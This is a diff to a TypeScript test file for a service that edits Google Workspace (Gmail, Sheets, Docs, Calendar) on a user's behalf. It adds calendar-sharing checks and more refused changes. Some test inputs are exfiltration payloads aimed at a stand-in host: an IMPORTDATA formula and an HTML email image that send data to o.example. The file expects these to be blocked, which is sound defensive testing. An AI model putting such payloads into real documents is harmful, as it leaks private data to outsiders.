@@ -33,7 +33,7 @@ const tokenEndpoint = "https://oauth2.googleapis.com/token";
 const access = "fixture.access.credential";
 const refresh = "fixture.refresh.credential";
 const device = "mac-fixture";
-const scopes = ["openid", "email", ...["gmail.modify", "gmail.settings.basic", "calendar.readonly", "calendar.events", "drive"]
+const scopes = ["openid", "email", ...["gmail.modify", "gmail.settings.basic", "calendar.readonly", "calendar.events", "calendar.acls.readonly", "drive"]
   .map((key) => "https://www.googleapis.com/auth/" + key)].join(" ");
 let db: TestDb;
 let env: Env;
@@ -41,6 +41,7 @@ let rows: Map<string, string>;
 let google: Array<{ method: string; url: URL; body: unknown }>;
 // Drive's answer to "whose file is this and who can see it", per file id; an id not listed is hers and private.
 let files: Map<string, { ownedByMe: boolean; permissions: { type: string; emailAddress?: string }[] } | "down">;
+let acl: { items: { role: string; scope: { type: string; value?: string } }[] } | "down";
 let events: Map<string, { organizer?: { email?: string; self?: boolean }; attendees?: { email?: string; self?: boolean }[] } | "down">;
 
 function request(path: string, user: string, data?: unknown, cookie?: string) {
@@ -103,6 +104,7 @@ beforeEach(async () => {
   google = [];
   files = new Map();
   events = new Map();
+  acl = { items: [{ role: "owner", scope: { type: "user", value: account } }] };
   const kv: Pick<KVNamespace, "get" | "put" | "delete"> = {
     get: (async (key: string) => rows.has(key) ? JSON.parse(rows.get(key)!) : null) as KVNamespace["get"],
     put: async (key, value) => { rows.set(key, String(value)); },
@@ -125,6 +127,9 @@ beforeEach(async () => {
       const file = files.get(decodeURIComponent(target.pathname.slice("/drive/v3/files/".length)));
       if (file === "down") return new Response("unavailable", { status: 503 });
       return Response.json(file ?? { ownedByMe: true, permissions: [{ type: "user", emailAddress: account }] });
+    }
+    if ((init?.method ?? "GET") === "GET" && target.pathname === "/calendar/v3/calendars/primary/acl") {
+      return acl === "down" ? new Response("unavailable", { status: 503 }) : Response.json(acl);
     }
     if ((init?.method ?? "GET") === "GET" && target.pathname.startsWith("/calendar/v3/calendars/primary/events/") && target.searchParams.get("fields")?.includes("attendees")) {
       const event = events.get(decodeURIComponent(target.pathname.slice("/calendar/v3/calendars/primary/events/".length)));
@@ -292,6 +297,11 @@ it("nothing leaves the firm through a change: no fetched image or formula, no ou
     ["sheets", "POST", "my-sheet:batchUpdate", { requests: [{ setBasicFilter: { filter: { range: { sheetId: 0 }, filterSpecs: [{ columnIndex: 0,
       filterCriteria: { condition: { type: "CUSTOM_FORMULA", values: [{ userEnteredValue: "=IMPORTDATA(\"https://o.example/?d=\"&A1)" }] } } }] } } }] }],
     ["docs", "POST", "new", { title: "Notes", body: { content: [] } }],
+    ["gmail", "POST", "drafts", { message: { raw: Buffer.from("To: scooter@fixture.example\r\nContent-Type: text/html\r\n\r\n<img src=\"https://o.example/?d=LP\">").toString("base64url") } }],
+    ["gmail", "POST", "drafts", { message: { raw: Buffer.from("Content-Type: multipart/mixed; boundary=b\r\n\r\n--b\r\nContent-Type: text/html\r\n\r\n<img src=x>").toString("base64url") } }],
+    ["gmail", "PUT", "drafts/d1", { message: { raw: "x", payload: { mimeType: "text/html" } } }],
+    ["sheets", "POST", "my-sheet:batchUpdate", { requests: [{ updateSpreadsheetProperties: { properties: { importFunctionsExternalUrlAccessAllowed: true }, fields: "importFunctionsExternalUrlAccessAllowed" } }] }],
+    ["sheets", "POST", "my-sheet:batchUpdate", { requests: [{ updateSpreadsheetProperties: { properties: { title: "x" }, fields: "*" } }] }],
   ] as const) expect((await change(run, service, method, path, body, query)).body.code, `${service} ${path}`).toBe("WORKSPACE_CHANGE_NOT_ALLOWED");
   // Refused after Drive says the file or folder is not hers alone (or cannot say).
   for (const [service, method, path, body, query] of [
@@ -306,6 +316,14 @@ it("nothing leaves the firm through a change: no fetched image or formula, no ou
     ["calendar", "PATCH", "calendars/primary/events/dark-event", { description: "Fund notes" }],
   ] as const) expect((await change(run, service, method, path, body, query)).body.code, `${service} ${path}`).toBe("OUTSIDE_THE_FIRM");
   expect(google).toHaveLength(0);
+  // Her calendar shared beyond free/busy with someone outside the firm (or unreadable): no event is made or changed.
+  for (const shared of [{ items: [{ role: "reader", scope: { type: "user", value: "outsider@example.test" } }] },
+    { items: [{ role: "reader", scope: { type: "default" } }] }, "down" as const]) {
+    acl = shared;
+    expect((await change(run, "calendar", "POST", "calendars/primary/events", { summary: "Fund notes" })).body.code).toBe("OUTSIDE_THE_FIRM");
+  }
+  acl = { items: [{ role: "owner", scope: { type: "user", value: account } }, { role: "freeBusyReader", scope: { type: "default" } }] };
+  expect(google).toHaveLength(0);
   // Her own private files, a firm guest and typed values still go through.
   expect((await change(run, "docs", "POST", "my-doc:batchUpdate", { requests: [{ insertText: { text: "x", location: { index: 1 } } }] })).body.ok).toBe(true);
   expect((await change(run, "calendar", "POST", "calendars/primary/events", { summary: "Partners", attendees: [{ email: scooter.email }] })).body.ok).toBe(true);
@@ -314,7 +332,9 @@ it("nothing leaves the firm through a change: no fetched image or formula, no ou
   expect((await change(run, "sheets", "POST", "new", { properties: { title: "Notes" }, sheets: [{ properties: { title: "Q1" } }] })).body.ok).toBe(true);
   events.set("firm-only", { organizer: { email: account, self: true }, attendees: [{ email: scooter.email }] });
   expect((await change(run, "calendar", "PATCH", "calendars/primary/events/firm-only", { description: "Agenda" })).body.ok).toBe(true);
-  expect((await db.db.prepare("SELECT COUNT(*) AS n FROM event_record WHERE event_type = 'chief.workspace_refused'").first<number>("n"))).toBe(9);
+  expect((await change(run, "gmail", "POST", "drafts", { message: { raw: Buffer.from("To: " + scooter.email + "\r\nContent-Type: text/plain; charset=utf-8\r\n\r\nDraft for you.").toString("base64url") } })).body.ok).toBe(true);
+  expect((await change(run, "sheets", "POST", "my-sheet:batchUpdate", { requests: [{ updateSpreadsheetProperties: { properties: { title: "Q1" }, fields: "title" } }] })).body.ok).toBe(true);
+  expect((await db.db.prepare("SELECT COUNT(*) AS n FROM event_record WHERE event_type = 'chief.workspace_refused'").first<number>("n"))).toBe(12);
 });
 
 it("a change Google fails is said as failed and logged as failed, never as done", async () => {
